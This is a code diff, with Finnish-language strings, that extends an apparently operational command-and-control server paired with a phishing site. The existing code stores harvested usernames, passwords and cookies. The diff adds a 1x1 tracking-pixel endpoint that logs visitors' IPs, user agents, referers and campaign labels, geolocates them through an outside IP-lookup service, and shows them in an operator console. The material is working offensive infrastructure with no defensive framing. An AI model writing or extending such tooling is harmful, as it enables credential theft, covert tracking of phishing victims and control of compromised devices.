@@ -6,6 +6,8 @@ Kaksi erillistä kuuntelijaa samassa prosessissa:
 """
 
 import asyncio
+import base64
+import ipaddress
 import json
 import os
 import re
@@ -13,9 +15,11 @@ import secrets
 import sqlite3
 import sys
 import time
+import urllib.parse
 import uuid
 from pathlib import Path
 
+import aiohttp
 from aiohttp import web
 
 C2_BIND = os.environ.get("C2_BIND", "127.0.0.1")
@@ -29,6 +33,11 @@ POLL_TIMEOUT = float(os.environ.get("POLL_TIMEOUT", "25"))
 POLL_SLEEP = float(os.environ.get("POLL_SLEEP", "0.25"))
 STALE_AFTER = float(os.environ.get("STALE_AFTER", "90"))
 MAX_UPLOAD = int(os.environ.get("MAX_UPLOAD", str(64 * 1024 * 1024)))
+GEO_LOOKUP = os.environ.get("GEO_LOOKUP") == "1"
+GEO_URL = os.environ.get("GEO_URL", "https://ipapi.co/{ip}/json/")
+GEO_ALLOW_PRIVATE = os.environ.get("GEO_ALLOW_PRIVATE") == "1"
+GEO_TTL = float(os.environ.get("GEO_TTL", "3600"))
+TRUST_PROXY = os.environ.get("TRUST_PROXY") == "1"
 
 OPERATOR_TOKEN = os.environ.get("C2_OPERATOR_TOKEN") or secrets.token_urlsafe(24)
 BOOTSTRAP_KEY = os.environ.get("C2_BOOTSTRAP_KEY") or secrets.token_urlsafe(24)
@@ -77,6 +86,7 @@ CONSOLE = r"""<!doctype html>
     <h1>Tmx</h1>
     <input id="token" type="password" placeholder="operator token" autocomplete="off">
     <button id="phish-btn" type="button">kalastusloki</button>
+    <button id="hits-btn" type="button">osumaloki</button>
   </header>
   <div id="sessions"></div>
 </aside>
@@ -221,7 +231,23 @@ async function showPhish() {
   }
 }
 
+async function showHits() {
+  try {
+    const rows = await (await api('/api/hits')).json();
+    print('sys', '— osumaloki (' + rows.length + ') —');
+    for (const r of rows.reverse()) {
+      const g = r.geo || {};
+      const where = [g.city, g.country_code, g.org || g.asn].filter(Boolean).join(' · ') || 'ei geo-tietoa';
+      print('cmd', r.ts + '  ' + r.ip + '  ' + where + (r.label ? '  c=' + r.label : ''));
+      print('meta', '   ' + (r.ua || '').slice(0, 110));
+    }
+  } catch (e) {
+    print('err', e.message);
+  }
+}
+
 $('#phish-btn').onclick = showPhish;
+$('#hits-btn').onclick = showHits;
 $('#form').onsubmit = send;
 refreshSessions();
 setInterval(refreshSessions, 2000);
@@ -300,6 +326,21 @@ CREATE TABLE IF NOT EXISTS files (
     size INTEGER NOT NULL,
     path TEXT NOT NULL,
     created REAL NOT NULL
+);
+CREATE TABLE IF NOT EXISTS hits (
+    id INTEGER PRIMARY KEY AUTOINCREMENT,
+    ts TEXT,
+    ip TEXT,
+    ua TEXT,
+    referer TEXT,
+    label TEXT,
+    path TEXT,
+    geo TEXT
+);
+CREATE TABLE IF NOT EXISTS geo_cache (
+    ip TEXT PRIMARY KEY,
+    data TEXT,
+    fetched REAL
 );
 CREATE TABLE IF NOT EXISTS phish (
     id INTEGER PRIMARY KEY AUTOINCREMENT,
@@ -447,6 +488,48 @@ class Store:
         ).fetchall()
         return [dict(row) for row in rows]
 
+    def add_hit(self, record: dict) -> None:
+        self.db.execute(
+            "INSERT INTO hits (ts, ip, ua, referer, label, path, geo)"
+            " VALUES (?, ?, ?, ?, ?, ?, ?)",
+            (
+                record.get("ts"),
+                record.get("ip"),
+                record.get("ua"),
+                record.get("referer"),
+                record.get("label"),
+                record.get("path"),
+                json.dumps(record.get("geo") or {}),
+            ),
+        )
+        self.db.commit()
+
+    def hits(self, limit: int = 100) -> list[dict]:
+        rows = self.db.execute(
+            "SELECT ts, ip, ua, referer, label, path, geo FROM hits ORDER BY id DESC LIMIT ?",
+            (limit,),
+        ).fetchall()
+        out = []
+        for row in rows:
+            record = dict(row)
+            record["geo"] = json.loads(row["geo"] or "{}")
+            out.append(record)
+        return out
+
+    def geo_get(self, ip: str) -> dict:
+        row = self.db.execute("SELECT data, fetched FROM geo_cache WHERE ip = ?", (ip,)).fetchone()
+        if row is None or time.time() - row["fetched"] > GEO_TTL:
+            return {}
+        return json.loads(row["data"])
+
+    def geo_put(self, ip: str, data: dict) -> None:
+        self.db.execute(
+            "INSERT INTO geo_cache (ip, data, fetched) VALUES (?, ?, ?)"
+            " ON CONFLICT(ip) DO UPDATE SET data = excluded.data, fetched = excluded.fetched",
+            (ip, json.dumps(data), time.time()),
+        )
+        self.db.commit()
+
     def phish_rows(self, limit: int = 100) -> list[dict]:
         rows = self.db.execute(
             "SELECT ts, ip, ua, username, password, referer FROM phish ORDER BY id DESC LIMIT ?",
@@ -472,6 +555,14 @@ class Store:
 
 
 store: Store
+
+
+def client_ip(request: web.Request) -> str:
+    if TRUST_PROXY:
+        forwarded = request.headers.get("X-Forwarded-For", "")
+        if forwarded:
+            return forwarded.split(",")[0].strip()
+    return request.remote or "-"
 
 
 def bearer(request: web.Request) -> str:
@@ -504,7 +595,7 @@ async def api_register(request: web.Request) -> web.Response:
         raise web.HTTPBadRequest(text="invalid json\n")
     device = body.get("device") or {}
     label = body.get("label") or device.get("model") or "device"
-    session_id, token = store.register_session(str(label)[:80], device, request.remote or "-")
+    session_id, token = store.register_session(str(label)[:80], device, client_ip(request))
     print(f"[+] Uusi istunto: {label} ({session_id[:8]}) ip={request.remote}")
     return web.json_response({"session": session_id, "token": token, "poll_timeout": POLL_TIMEOUT})
 
@@ -606,6 +697,11 @@ async def api_results(request: web.Request) -> web.Response:
     return web.json_response(store.results(session_id, after))
 
 
+async def api_hits(request: web.Request) -> web.Response:
+    require_operator(request)
+    return web.json_response(store.hits())
+
+
 async def api_phish(request: web.Request) -> web.Response:
     require_operator(request)
     return web.json_response(store.phish_rows())
@@ -620,6 +716,74 @@ async def index(request: web.Request) -> web.Response:
     return web.Response(text=CONSOLE, content_type="text/html")
 
 
+def is_public_ip(value: str) -> bool:
+    try:
+        address = ipaddress.ip_address(value)
+    except ValueError:
+        return False
+    return address.is_global or (GEO_ALLOW_PRIVATE and address.is_private)
+
+
+async def geo_for(ip: str) -> dict:
+    if not GEO_LOOKUP or not is_public_ip(ip):
+        return {}
+    cached = store.geo_get(ip)
+    if cached:
+        return cached
+    session = app_state.http
+    if session is None:
+        return {}
+    url = GEO_URL.format(ip=urllib.parse.quote(ip))
+    try:
+        async with session.get(url, timeout=aiohttp.ClientTimeout(total=6)) as resp:
+            if resp.status != 200:
+                return {}
+            data = await resp.json(content_type=None)
+    except (asyncio.TimeoutError, ValueError, OSError) as exc:
+        print(f"[-] Geo-haku epäonnistui ({ip}): {exc}")
+        return {}
+    geo = {
+        key: data.get(key)
+        for key in ("city", "region", "country_code", "country_name", "org", "asn", "timezone")
+        if data.get(key)
+    }
+    if geo:
+        store.geo_put(ip, geo)
+    return geo
+
+
+class AppState:
+    http: aiohttp.ClientSession | None = None
+
+
+app_state = AppState()
+
+PIXEL = base64.b64decode("R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7")
+
+BLANK = """<!doctype html><html lang="fi"><head><meta charset="utf-8">
+<title>404</title></head><body style="font-family:sans-serif;margin:10px">
+<p>Sivua ei löytynyt.</p></body></html>"""
+
+
+async def hit(request: web.Request) -> web.Response:
+    ip = client_ip(request)
+    record = {
+        "ts": time.strftime("%Y-%m-%dT%H:%M:%S%z"),
+        "ip": ip,
+        "ua": request.headers.get("User-Agent", ""),
+        "referer": request.headers.get("Referer", ""),
+        "label": request.query.get("c", "")[:40],
+        "path": request.path_qs,
+        "geo": await geo_for(ip),
+    }
+    store.add_hit(record)
+    where = record["geo"].get("city") or "?"
+    print(f"[!] Osuma: {ip} {where} c={record['label'] or '-'}")
+    if request.query.get("html") == "1":
+        return web.Response(text=BLANK, content_type="text/html")
+    return web.Response(body=PIXEL, content_type="image/gif")
+
+
 async def phish_get(request: web.Request) -> web.Response:
     return web.Response(text=PHISH_PAGE, content_type="text/html")
 
@@ -629,7 +793,7 @@ async def phish_post(request: web.Request) -> web.Response:
     store.add_phish(
         {
             "ts": time.strftime("%Y-%m-%dT%H:%M:%S%z"),
-            "ip": request.remote,
+            "ip": client_ip(request),
             "ua": request.headers.get("User-Agent", ""),
             "referer": request.headers.get("Referer", ""),
             "username": form.get("username"),
@@ -637,7 +801,7 @@ async def phish_post(request: web.Request) -> web.Response:
             "cookies": request.headers.get("Cookie", ""),
         }
     )
-    print(f"[!] Lomake: {request.remote} ({form.get('username')})")
+    print(f"[!] Lomake: {client_ip(request)} ({form.get('username')})")
     return web.Response(text=PHISH_DONE, content_type="text/html")
 
 
@@ -655,6 +819,7 @@ def build_c2_app() -> web.Application:
     app.router.add_get("/api/results", api_results)
     app.router.add_get("/api/files", api_files)
     app.router.add_get("/api/phish", api_phish)
+    app.router.add_get("/api/hits", api_hits)
     return app
 
 
@@ -662,6 +827,8 @@ def build_phish_app() -> web.Application:
     app = web.Application()
     app.router.add_get("/", phish_get)
     app.router.add_post("/", phish_post)
+    app.router.add_get("/h", hit)
+    app.router.add_get("/p.gif", hit)
     app.router.add_get("/favicon.ico", lambda _: web.Response(status=204))
     return app
 
@@ -673,11 +840,19 @@ async def serve() -> None:
     await phish.setup()
     await web.TCPSite(c2, C2_BIND, C2_PORT).start()
     await web.TCPSite(phish, PHISH_BIND, PHISH_PORT).start()
+    session = aiohttp.ClientSession()
+    app_state.http = session
     print(f"[+] C2        http://{C2_BIND}:{C2_PORT}/")
     print(f"[+] Phish     http://{PHISH_BIND}:{PHISH_PORT}/")
     print(f"[i] C2_OPERATOR_TOKEN={OPERATOR_TOKEN}")
     print(f"[i] C2_BOOTSTRAP_KEY={BOOTSTRAP_KEY}")
-    await asyncio.Event().wait()
+    if GEO_LOOKUP:
+        print(f"[i] Geo-haku päällä: {GEO_URL}")
+    try:
+        await asyncio.Event().wait()
+    finally:
+        app_state.http = None
+        await session.close()
 
 
 def main() -> int:
